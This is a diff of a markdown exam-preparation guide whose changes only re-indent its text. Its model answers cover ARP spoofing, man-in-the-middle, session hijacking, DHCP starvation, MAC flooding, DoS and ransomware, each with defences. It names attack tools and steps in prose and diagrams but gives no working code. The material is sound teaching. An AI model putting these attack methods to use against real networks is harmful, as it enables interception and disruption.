-    Why it is the standard way to launch a MITM attack on a LAN
-    - ARP has no authentication. Any host can send an unsolicited ARP reply and it will be believed. There is nothing to break — the protocol simply trusts.
-    - It requires no credentials — only physical or wireless access to the same broadcast domain.
-    - It is transparent — with IP forwarding enabled, connectivity is unaffected, so the user has no symptom to notice.
-    - It captures ALL traffic, not just one application, because it operates below the IP layer.
-    - It is bidirectional — poisoning both sides lets the attacker see and modify traffic in both directions.
-    - Tools are freely available — Ettercap, arpspoof, Cain & Abel make it a few keystrokes.
+   Why it is the standard way to launch a MITM attack on a LAN
+   - ARP has no authentication. Any host can send an unsolicited ARP reply and it will be believed. There is nothing to break — the protocol simply trusts.
+   - It requires no credentials — only physical or wireless access to the same broadcast domain.
+   - It is transparent — with IP forwarding enabled, connectivity is unaffected, so the user has no symptom to notice.
+   - It captures ALL traffic, not just one application, because it operates below the IP layer.
+   - It is bidirectional — poisoning both sides lets the attacker see and modify traffic in both directions.
+   - Tools are freely available — Ettercap, arpspoof, Cain & Abel make it a few keystrokes.
 
-    Prevention
-    - Dynamic ARP Inspection with DHCP snooping, static ARP entries for critical hosts, port security, VLAN segmentation, and end-to-end encryption (HTTPS, SSH, VPN) so intercepted traffic is useless.
+   Prevention
+   - Dynamic ARP Inspection with DHCP snooping, static ARP entries for critical hosts, port security, VLAN segmentation, and end-to-end encryption (HTTPS, SSH, VPN) so intercepted traffic is useless.
 
    The forged reply, drawn
    ![An attacker poisoning the ARP caches of a victim and a gateway so that traffic between them passes through the attacker's machine](images/arp-spoofing-gfg.png)
@@ -609,123 +609,123 @@ Answer: ARP spoofing is an attack in which forged ARP reply messages are sent on
 
 Answer:
 
-    | Point | Sniffing | Spoofing |
-    |---|---|---|
-    | Definition | Capturing and reading network traffic | Impersonating another identity |
-    | Attack type | Passive — only observes | Active — creates or alters data |
-    | Data modification | None | Yes, packets are forged |
-    | Goal | Steal information | Gain trust, redirect traffic, bypass controls |
-    | Victim awareness | Almost never detected | May be detected when something behaves oddly |
-    | Security goal breached | Confidentiality | Authentication and Integrity |
-    | Tools | Wireshark, tcpdump, Ettercap | Ettercap, hping3, arpspoof |
-    | Main defence | Encryption | Authentication, filtering, DAI, DNSSEC |
-    | Examples | Capturing packets on open Wi-Fi; MAC flooding to force a switch to broadcast | IP spoofing, ARP spoofing, MAC spoofing, DNS spoofing, email spoofing |
+   | Point | Sniffing | Spoofing |
+   |---|---|---|
+   | Definition | Capturing and reading network traffic | Impersonating another identity |
+   | Attack type | Passive — only observes | Active — creates or alters data |
+   | Data modification | None | Yes, packets are forged |
+   | Goal | Steal information | Gain trust, redirect traffic, bypass controls |
+   | Victim awareness | Almost never detected | May be detected when something behaves oddly |
+   | Security goal breached | Confidentiality | Authentication and Integrity |
+   | Tools | Wireshark, tcpdump, Ettercap | Ettercap, hping3, arpspoof |
+   | Main defence | Encryption | Authentication, filtering, DAI, DNSSEC |
+   | Examples | Capturing packets on open Wi-Fi; MAC flooding to force a switch to broadcast | IP spoofing, ARP spoofing, MAC spoofing, DNS spoofing, email spoofing |
 
-    Relationship between the two
-    - They are usually combined. On a switched network, sniffing alone captures very little, because the switch sends traffic only to the intended port.
-    - So the attacker first SPOOFS (ARP spoofing or MAC flooding) to redirect traffic to themselves, and then SNIFFS the redirected traffic.
-    - Spoofing is the means; sniffing is the objective.
+   Relationship between the two
+   - They are usually combined. On a switched network, sniffing alone captures very little, because the switch sends traffic only to the intended port.
+   - So the attacker first SPOOFS (ARP spoofing or MAC flooding) to redirect traffic to themselves, and then SNIFFS the redirected traffic.
+   - Spoofing is the means; sniffing is the objective.
 
 18. **(d) Explain the principle of man in the middle and session hijacking attack with appropriate diagrams.** *[BPSC Assistant Programmer (CSE) 2019 compact it 1134-1136 (ET: N/A)]*
 
 Answer:
 
-    (a) Man-in-the-Middle attack
-    - The attacker secretly positions themselves between two communicating parties, relaying and possibly altering the messages, while both believe they are talking directly to each other.
+   (a) Man-in-the-Middle attack
+   - The attacker secretly positions themselves between two communicating parties, relaying and possibly altering the messages, while both believe they are talking directly to each other.
 
-    ![A man-in-the-middle attack: the attacker sits between the two parties, intercepting every message, reading or changing it, and relaying it on, while both parties believe the channel is direct](images/mitm-attack-gfg.jpg)
+   ![A man-in-the-middle attack: the attacker sits between the two parties, intercepting every message, reading or changing it, and relaying it on, while both parties believe the channel is direct](images/mitm-attack-gfg.jpg)
 
-    *The attack works because neither party ever verifies **who** is at the other end. That is exactly what a certificate, and the certificate warning your browser shows, is there to prevent. (Diagram: GeeksforGeeks, "Man in the Middle (MITM) Attack".)*
+   *The attack works because neither party ever verifies **who** is at the other end. That is exactly what a certificate, and the certificate warning your browser shows, is there to prevent. (Diagram: GeeksforGeeks, "Man in the Middle (MITM) Attack".)*
 
-    Principle
-    - The attack succeeds because there is no authentication of the endpoints. Neither party can verify who they are actually talking to.
-    - Achieved by ARP spoofing, DNS spoofing, a rogue Wi-Fi access point, or SSL stripping.
-    - Defence: end-to-end encryption with certificate validation (HTTPS/TLS), HSTS, VPN, DAI and DHCP snooping.
+   Principle
+   - The attack succeeds because there is no authentication of the endpoints. Neither party can verify who they are actually talking to.
+   - Achieved by ARP spoofing, DNS spoofing, a rogue Wi-Fi access point, or SSL stripping.
+   - Defence: end-to-end encryption with certificate validation (HTTPS/TLS), HSTS, VPN, DAI and DHCP snooping.
 
-    (b) Session hijacking attack
-    - The attacker takes over an ALREADY AUTHENTICATED session by stealing or predicting the session identifier, so no password is ever needed.
+   (b) Session hijacking attack
+   - The attacker takes over an ALREADY AUTHENTICATED session by stealing or predicting the session identifier, so no password is ever needed.
 
-    ```
-    SESSION HIJACKING
+   ```
+   SESSION HIJACKING
 
-    1. User logs in with username + password
-          User -------------------------------> Server
+   1. User logs in with username + password
+         User -------------------------------> Server
 
-    2. Server issues a session cookie
-          User <------- Set-Cookie: SID=ABC123 -- Server
+   2. Server issues a session cookie
+         User <------- Set-Cookie: SID=ABC123 -- Server
 
-    3. Attacker STEALS that cookie
-          - by sniffing unencrypted HTTP traffic, or
-          - through an XSS script that reads document.cookie, or
-          - by predicting a weak, sequential session ID
+   3. Attacker STEALS that cookie
+         - by sniffing unencrypted HTTP traffic, or
+         - through an XSS script that reads document.cookie, or
+         - by predicting a weak, sequential session ID
 
-    4. Attacker replays the cookie
-          Attacker ----- Cookie: SID=ABC123 ---> Server
-          Server sees a valid session and serves the USER's account.
-          The password was never needed.
+   4. Attacker replays the cookie
+         Attacker ----- Cookie: SID=ABC123 ---> Server
+         Server sees a valid session and serves the USER's account.
+         The password was never needed.
 
-    DEFENCE  HTTPS everywhere; cookies marked Secure, HttpOnly and SameSite;
-             long random session IDs; regenerate the ID at login; short
-             idle timeouts; bind the session to the IP or user agent.
-    ```
+   DEFENCE  HTTPS everywhere; cookies marked Secure, HttpOnly and SameSite;
+            long random session IDs; regenerate the ID at login; short
+            idle timeouts; bind the session to the IP or user agent.
+   ```
 
-    Principle
-    - HTTP is stateless, so after login the server identifies the user only by a session token. Whoever holds that token IS the user as far as the server is concerned.
-    - How the token is obtained: packet sniffing on an unencrypted connection, XSS reading `document.cookie`, session fixation (forcing a known session ID on the victim), or predicting a weakly generated ID.
+   Principle
+   - HTTP is stateless, so after login the server identifies the user only by a session token. Whoever holds that token IS the user as far as the server is concerned.
+   - How the token is obtained: packet sniffing on an unencrypted connection, XSS reading `document.cookie`, session fixation (forcing a known session ID on the victim), or predicting a weakly generated ID.
 
-    Defence
-    - Always use HTTPS, so the cookie cannot be sniffed.
-    - Mark cookies HttpOnly (blocks JavaScript access, defeating XSS theft) and Secure (never sent over HTTP), with SameSite set.
-    - Regenerate the session ID on login, which defeats session fixation.
-    - Use long random session IDs, short timeouts, and re-authentication for sensitive actions.
-    - Bind the session to the client IP or device fingerprint where practical.
+   Defence
+   - Always use HTTPS, so the cookie cannot be sniffed.
+   - Mark cookies HttpOnly (blocks JavaScript access, defeating XSS theft) and Secure (never sent over HTTP), with SameSite set.
+   - Regenerate the session ID on login, which defeats session fixation.
+   - Use long random session IDs, short timeouts, and re-authentication for sensitive actions.
+   - Bind the session to the client IP or device fingerprint where practical.
 
-    Difference between the two
-    - MITM intercepts the CHANNEL and can read everything from the start. Session hijacking steals the CREDENTIAL TOKEN and impersonates the user afterwards, often without ever seeing the traffic again.
+   Difference between the two
+   - MITM intercepts the CHANNEL and can read everything from the start. Session hijacking steals the CREDENTIAL TOKEN and impersonates the user afterwards, often without ever seeing the traffic again.
 
 19. **(b) What is DHCP Starvation Attack? Explain briefly.** *[BPSC Assistant Programmer (CSE) 2019 compact it 1138 (ET: N/A)]*
 
 Answer: DHCP starvation is a denial-of-service attack in which the attacker exhausts the DHCP server's entire pool of IP addresses, so no legitimate client can obtain one.
 
-    How it works
-    - The attacker sends a rapid flood of DHCPDISCOVER messages, each carrying a different randomly generated (spoofed) source MAC address.
-    - The DHCP server treats every one as a genuine new client and reserves an address for it.
-    - Within seconds the whole scope is leased to non-existent clients.
-    - A real client requesting an address receives no offer and cannot join the network.
+   How it works
+   - The attacker sends a rapid flood of DHCPDISCOVER messages, each carrying a different randomly generated (spoofed) source MAC address.
+   - The DHCP server treats every one as a genuine new client and reserves an address for it.
+   - Within seconds the whole scope is leased to non-existent clients.
+   - A real client requesting an address receives no offer and cannot join the network.
 
-    Why it matters — what follows
-    - Starvation is usually only stage one. Once the legitimate server cannot respond, the attacker starts a rogue DHCP server which answers clients with a valid IP but a malicious default gateway and DNS server.
-    - All client traffic then flows through the attacker, establishing a Man-in-the-Middle position for sniffing, modification and DNS redirection.
+   Why it matters — what follows
+   - Starvation is usually only stage one. Once the legitimate server cannot respond, the attacker starts a rogue DHCP server which answers clients with a valid IP but a malicious default gateway and DNS server.
+   - All client traffic then flows through the attacker, establishing a Man-in-the-Middle position for sniffing, modification and DNS redirection.
 
-    Prevention
-    - DHCP snooping — only the port facing the legitimate DHCP server is trusted; offers from any other port are dropped.
-    - Rate limiting DHCP messages on untrusted ports, which stops the flood itself.
-    - Port security limiting MAC addresses per port.
-    - 802.1X authentication so unauthorised devices cannot connect.
+   Prevention
+   - DHCP snooping — only the port facing the legitimate DHCP server is trusted; offers from any other port are dropped.
+   - Rate limiting DHCP messages on untrusted ports, which stops the flood itself.
+   - Port security limiting MAC addresses per port.
+   - 802.1X authentication so unauthorised devices cannot connect.
 
 20. **Briefly describe about DoS, IP address spoofing and Man-in-the-middle attacks.** *[BPDB Assistant Engineer (CSE) 2018 compact it 1215 (ET: N/A)]*
 
 Answer:
 
-    (a) DoS — Denial of Service
-    - Makes a service unavailable to legitimate users by exhausting bandwidth, CPU, memory or the connection table.
-    - Methods: SYN flood, UDP flood, ICMP flood, Ping of Death, Slowloris.
-    - DDoS is the distributed form using a botnet of thousands of machines, which is far harder to filter because traffic comes from everywhere.
-    - Attacks availability. Mitigation: rate limiting, firewalls and IPS, DDoS scrubbing services, CDN, SYN cookies.
+   (a) DoS — Denial of Service
+   - Makes a service unavailable to legitimate users by exhausting bandwidth, CPU, memory or the connection table.
+   - Methods: SYN flood, UDP flood, ICMP flood, Ping of Death, Slowloris.
+   - DDoS is the distributed form using a botnet of thousands of machines, which is far harder to filter because traffic comes from everywhere.
+   - Attacks availability. Mitigation: rate limiting, firewalls and IPS, DDoS scrubbing services, CDN, SYN cookies.
 
-    (b) IP address spoofing
-    - The attacker forges the source IP address in packet headers so the packet appears to come from a trusted or different host.
-    - Uses: hiding the real origin during a DoS attack; bypassing IP-based access control lists; enabling amplification attacks, where a small spoofed request to a DNS or NTP server sends a large reply to the victim.
-    - Limitation for the attacker: replies go to the spoofed address, not back to them, so spoofing suits one-way floods rather than interactive sessions.
-    - Prevention: ingress and egress filtering (BCP 38) at the ISP, reverse path forwarding checks, and authentication that does not rely on source IP alone.
+   (b) IP address spoofing
+   - The attacker forges the source IP address in packet headers so the packet appears to come from a trusted or different host.
+   - Uses: hiding the real origin during a DoS attack; bypassing IP-based access control lists; enabling amplification attacks, where a small spoofed request to a DNS or NTP server sends a large reply to the victim.
+   - Limitation for the attacker: replies go to the spoofed address, not back to them, so spoofing suits one-way floods rather than interactive sessions.
+   - Prevention: ingress and egress filtering (BCP 38) at the ISP, reverse path forwarding checks, and authentication that does not rely on source IP alone.
 
-    (c) Man-in-the-Middle attack
-    - The attacker secretly relays and possibly alters communication between two parties who believe they are talking directly.
-    - Methods: ARP spoofing, DNS spoofing, rogue Wi-Fi access point, SSL stripping, session hijacking.
-    - Impact: credential theft, transaction modification, malware injection.
-    - Prevention: HTTPS/TLS with certificate validation, HSTS, VPN, Dynamic ARP Inspection, DHCP snooping, DNSSEC, and multi-factor authentication.
+   (c) Man-in-the-Middle attack
+   - The attacker secretly relays and possibly alters communication between two parties who believe they are talking directly.
+   - Methods: ARP spoofing, DNS spoofing, rogue Wi-Fi access point, SSL stripping, session hijacking.
+   - Impact: credential theft, transaction modification, malware injection.
+   - Prevention: HTTPS/TLS with certificate validation, HSTS, VPN, Dynamic ARP Inspection, DHCP snooping, DNSSEC, and multi-factor authentication.
 
-    - Relationship: IP spoofing is a TECHNIQUE that supports both of the others — it hides the source in a DoS flood and helps impersonate a trusted host in a MITM setup.
+   - Relationship: IP spoofing is a TECHNIQUE that supports both of the others — it hides the source in a DoS flood and helps impersonate a trusted host in a MITM setup.
 
    Three attacks compared
    ![A man-in-the-middle attacker intercepting traffic between two hosts](images/mitm-attack-gfg.jpg)
@@ -736,23 +736,23 @@ Answer:
 
 Answer: MAC flooding is an attack that overflows a switch's CAM (MAC address) table by sending thousands of frames with forged source MAC addresses, forcing the switch to abandon selective forwarding.
 
-    How it works
-    - A switch keeps a fixed-size table mapping MAC addresses to ports.
-    - The attacker floods it with random source MACs until the table is full.
-    - Legitimate mappings are evicted.
-    - With no entry for a destination, the switch must flood every frame out of all ports — it behaves like a hub.
+   How it works
+   - A switch keeps a fixed-size table mapping MAC addresses to ports.
+   - The attacker floods it with random source MACs until the table is full.
+   - Legitimate mappings are evicted.
+   - With no entry for a destination, the switch must flood every frame out of all ports — it behaves like a hub.
 
-    How the attacker benefits
-    - Traffic sniffing — the attacker now receives copies of frames intended for other hosts, and can capture unencrypted passwords, emails, FTP credentials and session cookies.
-    - Session hijacking — captured session cookies allow the attacker to impersonate a logged-in user without a password.
-    - Reconnaissance — seeing all LAN traffic reveals the network layout, servers, protocols in use and naming conventions, which guides the next stage of attack.
-    - Man-in-the-Middle preparation — combined with ARP spoofing, this becomes full interception with the ability to modify traffic.
-    - Denial of Service side effect — flooding every port degrades performance for everyone and can crash the switch.
-    - Bypasses VLAN separation in some cases, if the switch fails open badly.
+   How the attacker benefits
+   - Traffic sniffing — the attacker now receives copies of frames intended for other hosts, and can capture unencrypted passwords, emails, FTP credentials and session cookies.
+   - Session hijacking — captured session cookies allow the attacker to impersonate a logged-in user without a password.
+   - Reconnaissance — seeing all LAN traffic reveals the network layout, servers, protocols in use and naming conventions, which guides the next stage of attack.
+   - Man-in-the-Middle preparation — combined with ARP spoofing, this becomes full interception with the ability to modify traffic.
+   - Denial of Service side effect — flooding every port degrades performance for everyone and can crash the switch.
+   - Bypasses VLAN separation in some cases, if the switch fails open badly.
 
-    Prevention
-    - Port security — limit MAC addresses per port with a violation action of shutdown or restrict. This is the direct fix.
-    - Sticky MAC binding, 802.1X authentication, VLAN segmentation, disabling unused ports, monitoring CAM table size, and encryption so that captured traffic is unreadable.
+   Prevention
+   - Port security — limit MAC addresses per port with a violation action of shutdown or restrict. This is the direct fix.
+   - Sticky MAC binding, 802.1X authentication, VLAN segmentation, disabling unused ports, monitoring CAM table size, and encryption so that captured traffic is unreadable.
 
 ### Cyber Attack Overview & Classification (10)
 
@@ -853,42 +853,42 @@ Answer:
 
 Answer:
 
-    (a) Encryption and Decryption
-    - Encryption converts readable data (plaintext) into an unreadable form (ciphertext) using an algorithm and a key, so that anyone intercepting it cannot understand it.
-    - Decryption is the reverse — converting ciphertext back to plaintext using the correct key.
+   (a) Encryption and Decryption
+   - Encryption converts readable data (plaintext) into an unreadable form (ciphertext) using an algorithm and a key, so that anyone intercepting it cannot understand it.
+   - Decryption is the reverse — converting ciphertext back to plaintext using the correct key.
 
-    ```
-    Plaintext --[Encryption algorithm + Key]--> Ciphertext
-    Ciphertext --[Decryption algorithm + Key]--> Plaintext
-    ```
+   ```
+   Plaintext --[Encryption algorithm + Key]--> Ciphertext
+   Ciphertext --[Decryption algorithm + Key]--> Plaintext
+   ```
 
-    - Symmetric encryption — the SAME key encrypts and decrypts. Fast, suitable for bulk data. Examples: AES, DES, 3DES. Problem: securely sharing the key.
-    - Asymmetric encryption — a PUBLIC key encrypts and a PRIVATE key decrypts. Solves key distribution but is slow. Examples: RSA, ECC.
-    - In practice both are combined: asymmetric encryption exchanges a symmetric session key, then symmetric encryption carries the actual data. This is exactly how HTTPS works.
+   - Symmetric encryption — the SAME key encrypts and decrypts. Fast, suitable for bulk data. Examples: AES, DES, 3DES. Problem: securely sharing the key.
+   - Asymmetric encryption — a PUBLIC key encrypts and a PRIVATE key decrypts. Solves key distribution but is slow. Examples: RSA, ECC.
+   - In practice both are combined: asymmetric encryption exchanges a symmetric session key, then symmetric encryption carries the actual data. This is exactly how HTTPS works.
 
-    (b) Cyber security
-    - Protecting systems, networks and data from digital attack, damage and unauthorised access, with the goals of Confidentiality, Integrity and Availability.
+   (b) Cyber security
+   - Protecting systems, networks and data from digital attack, damage and unauthorised access, with the goals of Confidentiality, Integrity and Availability.
 
-    (c) Top 10 cyber attacks
-    - Phishing, Malware, Ransomware, DoS/DDoS, Man-in-the-Middle, SQL Injection, Cross-Site Scripting (XSS), Password attack (brute force, credential stuffing), Zero-day exploit, Insider threat.
+   (c) Top 10 cyber attacks
+   - Phishing, Malware, Ransomware, DoS/DDoS, Man-in-the-Middle, SQL Injection, Cross-Site Scripting (XSS), Password attack (brute force, credential stuffing), Zero-day exploit, Insider threat.
 
 4. **Difference between active and passive atack.** *[BEPZA Programmer 03.11.2023 compact it 562 (ET: N/A)]*
 
 Answer:
 
-    | Point | Passive Attack | Active Attack |
-    |---|---|---|
-    | Objective | Obtain information only | Alter data or disrupt operation |
-    | Effect on data | Data is NOT modified | Data IS modified, created or destroyed |
-    | Effect on system | System keeps working normally | System operation is affected |
-    | Detection | Very hard — nothing changes | Comparatively easy — the change is visible |
-    | Prevention vs detection | Prevention is the priority (encryption) | Detection and recovery are the priority |
-    | Security goal violated | Confidentiality | Integrity and Availability |
-    | Types | Eavesdropping / traffic sniffing, traffic analysis | Masquerade, replay, message modification, DoS |
-    | Countermeasure | Encryption — the attacker sees only ciphertext | Digital signatures, hashing, MAC, IDS, firewalls |
-    | Example | Capturing packets on an open Wi-Fi network | Changing the account number in a fund transfer |
+   | Point | Passive Attack | Active Attack |
+   |---|---|---|
+   | Objective | Obtain information only | Alter data or disrupt operation |
+   | Effect on data | Data is NOT modified | Data IS modified, created or destroyed |
+   | Effect on system | System keeps working normally | System operation is affected |
+   | Detection | Very hard — nothing changes | Comparatively easy — the change is visible |
+   | Prevention vs detection | Prevention is the priority (encryption) | Detection and recovery are the priority |
+   | Security goal violated | Confidentiality | Integrity and Availability |
+   | Types | Eavesdropping / traffic sniffing, traffic analysis | Masquerade, replay, message modification, DoS |
+   | Countermeasure | Encryption — the attacker sees only ciphertext | Digital signatures, hashing, MAC, IDS, firewalls |
+   | Example | Capturing packets on an open Wi-Fi network | Changing the account number in a fund transfer |
 
-    - Key insight: passive attacks are hard to DETECT but easy to PREVENT with encryption. Active attacks are hard to PREVENT but easier to DETECT with integrity checks. Security design therefore uses encryption against the first and hashing plus monitoring against the second.
+   - Key insight: passive attacks are hard to DETECT but easy to PREVENT with encryption. Active attacks are hard to PREVENT but easier to DETECT with integrity checks. Security design therefore uses encryption against the first and hashing plus monitoring against the second.
 
    Active against passive
    ![An active attack, in which the attacker modifies or injects traffic and so alters the data or the system](images/active-attack-gfg.png)
@@ -934,30 +934,30 @@ Answer:
 
 Answer:
 
-    (a) Cyber security
-    - The practice of protecting computers, networks, programs and data from unauthorised access, attack, damage and disruption.
-    - Its three goals are the CIA triad: Confidentiality (only authorised people see the data), Integrity (data is not altered), Availability (systems work when needed).
-    - Domains: network security, application security, information security, operational security, disaster recovery and end-user education.
+   (a) Cyber security
+   - The practice of protecting computers, networks, programs and data from unauthorised access, attack, damage and disruption.
+   - Its three goals are the CIA triad: Confidentiality (only authorised people see the data), Integrity (data is not altered), Availability (systems work when needed).
+   - Domains: network security, application security, information security, operational security, disaster recovery and end-user education.
 
-    (b) Top 10 cyber attacks
-    - Phishing, Malware, Ransomware, DoS/DDoS, Man-in-the-Middle, SQL Injection, Cross-Site Scripting, Password attack, Zero-day exploit, Insider threat / social engineering.
+   (b) Top 10 cyber attacks
+   - Phishing, Malware, Ransomware, DoS/DDoS, Man-in-the-Middle, SQL Injection, Cross-Site Scripting, Password attack, Zero-day exploit, Insider threat / social engineering.
 
-    (c) Ransomware
-    - Malware that encrypts the victim's files and demands a ransom, usually in cryptocurrency, for the decryption key.
-    - How it spreads — phishing email attachments, malicious links, exploiting unpatched vulnerabilities, compromised RDP with weak passwords, and drive-by downloads.
-    - Stages — infection → establish persistence → spread laterally across the network → often exfiltrate data first → encrypt files → display the ransom note.
-    - Double extortion is now standard: attackers steal the data before encrypting, then threaten to publish it even if backups exist.
-    - Examples — WannaCry (2017), Petya/NotPetya, Ryuk, LockBit.
-    - Prevention — regular OFFLINE and immutable backups with tested restores, prompt patching, email filtering, endpoint detection and response, network segmentation to limit spread, least privilege, disabling unnecessary RDP, and staff awareness.
-    - Response — isolate infected machines immediately, do not pay (payment funds further crime and does not guarantee recovery), restore from clean backups, and report to the authorities.
+   (c) Ransomware
+   - Malware that encrypts the victim's files and demands a ransom, usually in cryptocurrency, for the decryption key.
+   - How it spreads — phishing email attachments, malicious links, exploiting unpatched vulnerabilities, compromised RDP with weak passwords, and drive-by downloads.
+   - Stages — infection → establish persistence → spread laterally across the network → often exfiltrate data first → encrypt files → display the ransom note.
+   - Double extortion is now standard: attackers steal the data before encrypting, then threaten to publish it even if backups exist.
+   - Examples — WannaCry (2017), Petya/NotPetya, Ryuk, LockBit.
+   - Prevention — regular OFFLINE and immutable backups with tested restores, prompt patching, email filtering, endpoint detection and response, network segmentation to limit spread, least privilege, disabling unnecessary RDP, and staff awareness.
+   - Response — isolate infected machines immediately, do not pay (payment funds further crime and does not guarantee recovery), restore from clean backups, and report to the authorities.
 
-    (d) DDoS attack
-    - A Distributed Denial of Service attack floods a target from thousands of compromised machines (a botnet) so that legitimate users cannot reach the service.
-    - Types — volumetric (UDP flood, DNS amplification), protocol (SYN flood), and application layer (HTTP flood, Slowloris).
-    - Motives — extortion, competitive sabotage, hacktivism, or as a distraction while another attack is carried out.
-    - Mitigation — DDoS scrubbing services, CDN, rate limiting, SYN cookies, anycast distribution, over-provisioned bandwidth, and a pre-agreed response plan with the ISP.
+   (d) DDoS attack
+   - A Distributed Denial of Service attack floods a target from thousands of compromised machines (a botnet) so that legitimate users cannot reach the service.
+   - Types — volumetric (UDP flood, DNS amplification), protocol (SYN flood), and application layer (HTTP flood, Slowloris).
+   - Motives — extortion, competitive sabotage, hacktivism, or as a distraction while another attack is carried out.
+   - Mitigation — DDoS scrubbing services, CDN, rate limiting, SYN cookies, anycast distribution, over-provisioned bandwidth, and a pre-agreed response plan with the ISP.
 
-    - Contrast worth stating: ransomware attacks INTEGRITY and CONFIDENTIALITY (data is encrypted and stolen); DDoS attacks AVAILABILITY only (data is untouched, but nobody can reach it).
+   - Contrast worth stating: ransomware attacks INTEGRITY and CONFIDENTIALITY (data is encrypted and stolen); DDoS attacks AVAILABILITY only (data is untouched, but nobody can reach it).
 
    The DDoS half of the question
    ![A botnet of infected computers directed by an attacker to flood a victim server simultaneously](images/ddos-botnet-gfg.png)
@@ -968,31 +968,31 @@ Answer:
 
 Answer:
 
-    | Point | Active Attack | Passive Attack |
-    |---|---|---|
-    | Goal | Modify data or disrupt service | Observe and collect information only |
-    | Data modification | Yes | No |
-    | System impact | Operation is disturbed | Operation continues normally |
-    | Victim awareness | Usually becomes aware eventually | Usually never becomes aware |
-    | Detection | Easier — changes are visible | Very difficult — nothing changes |
-    | Prevention | Difficult | Easier — encryption defeats it |
-    | Security goal breached | Integrity and Availability | Confidentiality |
-    | Main defence | Digital signature, hashing, IDS, firewall | Encryption |
-    | Examples | Masquerade, replay attack, message modification, DoS, session hijacking | Eavesdropping, packet sniffing, traffic analysis |
+   | Point | Active Attack | Passive Attack |
+   |---|---|---|
+   | Goal | Modify data or disrupt service | Observe and collect information only |
+   | Data modification | Yes | No |
+   | System impact | Operation is disturbed | Operation continues normally |
+   | Victim awareness | Usually becomes aware eventually | Usually never becomes aware |
+   | Detection | Easier — changes are visible | Very difficult — nothing changes |
+   | Prevention | Difficult | Easier — encryption defeats it |
+   | Security goal breached | Integrity and Availability | Confidentiality |
+   | Main defence | Digital signature, hashing, IDS, firewall | Encryption |
+   | Examples | Masquerade, replay attack, message modification, DoS, session hijacking | Eavesdropping, packet sniffing, traffic analysis |
 
-    Sub-types of each
+   Sub-types of each
 
-    Active
-    - Masquerade — pretending to be another entity.
-    - Replay — capturing a valid message and re-sending it later.
-    - Modification — altering a message in transit.
-    - Denial of Service — blocking legitimate access.
+   Active
+   - Masquerade — pretending to be another entity.
+   - Replay — capturing a valid message and re-sending it later.
+   - Modification — altering a message in transit.
+   - Denial of Service — blocking legitimate access.
 
-    Passive
-    - Release of message contents — reading the actual data.
-    - Traffic analysis — even with encrypted content, observing who talks to whom, how often and how much, which can reveal a great deal.
+   Passive
+   - Release of message contents — reading the actual data.
+   - Traffic analysis — even with encrypted content, observing who talks to whom, how often and how much, which can reveal a great deal.
 
-    - Design principle: focus on PREVENTING passive attacks with encryption, and on DETECTING and RECOVERING from active attacks with integrity checks and monitoring.
+   - Design principle: focus on PREVENTING passive attacks with encryption, and on DETECTING and RECOVERING from active attacks with integrity checks and monitoring.
 
    Why unauthenticated key exchange fails
    ![A man-in-the-middle attack in which the attacker intercepts and relays the traffic between two parties](images/mitm-attack-gfg.jpg)
@@ -1008,105 +1008,105 @@ Answer:
 
 Answer: The specific list was not printed with the question, so the standard classification is given.
 
-    Client-side attacks — execute in the user's browser or on the user's machine
+   Client-side attacks — execute in the user's browser or on the user's machine
 
-    | Attack | How it targets the client |
-    |---|---|
-    | Cross-Site Scripting (XSS) | Malicious script runs in the victim's browser |
-    | Cross-Site Request Forgery (CSRF) | The victim's browser is tricked into sending an authenticated request |
-    | Clickjacking | An invisible frame captures the victim's clicks |
-    | Drive-by download | Malware installs when a page is merely visited |
-    | Phishing | The user is deceived into giving up credentials |
-    | Session hijacking (cookie theft) | A stolen cookie is used from the attacker's browser |
-    | Malicious browser extension | Runs with the user's privileges |
+   | Attack | How it targets the client |
+   |---|---|
+   | Cross-Site Scripting (XSS) | Malicious script runs in the victim's browser |
+   | Cross-Site Request Forgery (CSRF) | The victim's browser is tricked into sending an authenticated request |
+   | Clickjacking | An invisible frame captures the victim's clicks |
+   | Drive-by download | Malware installs when a page is merely visited |
+   | Phishing | The user is deceived into giving up credentials |
+   | Session hijacking (cookie theft) | A stolen cookie is used from the attacker's browser |
+   | Malicious browser extension | Runs with the user's privileges |
 
-    Server-side attacks — execute on the web or database server
+   Server-side attacks — execute on the web or database server
 
-    | Attack | How it targets the server |
-    |---|---|
-    | SQL Injection | Malicious SQL runs against the server's database |
-    | Command Injection | OS commands run on the server |
-    | Remote Code Execution | Attacker's code runs on the server |
-    | File inclusion (LFI / RFI) | The server reads or executes an unintended file |
-    | Directory traversal | Files outside the web root are read from the server |
-    | Server-Side Request Forgery (SSRF) | The server is made to send requests on the attacker's behalf |
-    | Buffer overflow | Server memory is corrupted to run injected code |
+   | Attack | How it targets the server |
+   |---|---|
+   | SQL Injection | Malicious SQL runs against the server's database |
+   | Command Injection | OS commands run on the server |
+   | Remote Code Execution | Attacker's code runs on the server |
+   | File inclusion (LFI / RFI) | The server reads or executes an unintended file |
+   | Directory traversal | Files outside the web root are read from the server |
+   | Server-Side Request Forgery (SSRF) | The server is made to send requests on the attacker's behalf |
+   | Buffer overflow | Server memory is corrupted to run injected code |
 
-    Attacks affecting both or the network in between
-    - Man-in-the-Middle, DoS/DDoS, DNS spoofing, ARP spoofing, brute-force login attempts.
+   Attacks affecting both or the network in between
+   - Man-in-the-Middle, DoS/DDoS, DNS spoofing, ARP spoofing, brute-force login attempts.
 
-    Rule for deciding
-    - Ask WHERE THE MALICIOUS CODE EXECUTES. If it runs in the victim's browser, it is client-side; if it runs on the server, it is server-side. XSS is client-side even though the payload is stored on the server, because it executes in another user's browser.
+   Rule for deciding
+   - Ask WHERE THE MALICIOUS CODE EXECUTES. If it runs in the victim's browser, it is client-side; if it runs on the server, it is server-side. XSS is client-side even though the payload is stored on the server, because it executes in another user's browser.
 
 9. **Write down ten name of different attack through internet.** *[Sonali & Janata Bank Officer (IT/ICT) 2019 compact it 1105-1106 (ET: AUST)]*, *[Probashi Kallyan Bank Programmer 2019 compact it 1158 (ET: AUST)]*
 
 Answer: Ten common internet-based attacks:
 
-    - Phishing — impersonating a trusted party by email or SMS to steal credentials.
-    - Malware — virus, worm, trojan or spyware installed to damage or spy on a system.
-    - Ransomware — encrypts the victim's files and demands payment for the key.
-    - DoS / DDoS — floods a service so legitimate users cannot reach it.
-    - Man-in-the-Middle (MITM) — intercepts and possibly alters communication between two parties.
-    - SQL Injection — inserts malicious SQL into an input field to read or destroy a database.
-    - Cross-Site Scripting (XSS) — injects script into a web page that runs in other users' browsers.
-    - Password attack — brute force, dictionary attack or credential stuffing to guess or reuse passwords.
-    - DNS spoofing / pharming — poisons DNS so a correctly typed address leads to a fake site.
